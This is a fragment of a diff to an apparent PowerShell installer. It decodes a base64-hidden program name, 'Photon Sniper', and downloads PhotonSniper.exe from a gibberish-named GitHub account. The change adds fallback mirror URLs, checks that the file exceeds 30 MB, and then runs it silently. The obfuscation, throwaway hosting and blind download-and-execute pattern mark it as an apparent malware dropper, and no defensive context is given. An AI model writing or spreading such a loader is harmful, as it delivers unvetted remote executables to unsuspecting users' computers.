@@ -5,6 +5,13 @@ $n=[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('UGhvdG9uIFNuaXBl
 $d=Join-Path $env:LOCALAPPDATA ('Programs\'+$n)
 New-Item -ItemType Directory -Force -Path $d | Out-Null
 $exe=Join-Path $d 'PhotonSniper.exe'
-$u='https://sosksksjxjsjsjsus-creator.github.io/photon-sniper/assets/'
-Invoke-WebRequest -UseBasicParsing -Uri ($u+'PhotonSniper.exe') -OutFile $exe
+$u=@(
+ 'https://sosksksjxjsjsjsus-creator.github.io/photon-sniper/assets/PhotonSniper.exe',
+ 'https://raw.githack.com/sosksksjxjsjsjsus-creator/photon-sniper/main/assets/PhotonSniper.exe',
+ 'https://raw.githubusercontent.com/sosksksjxjsjsjsus-creator/photon-sniper/main/assets/PhotonSniper.exe'
+)
+foreach($x in $u){
+ Invoke-WebRequest -UseBasicParsing -Uri $x -OutFile $exe
+ if((Test-Path $exe) -and ((Get-Item $exe).Length -gt 30000000)){break}
+}
 Start-Process -FilePath $exe
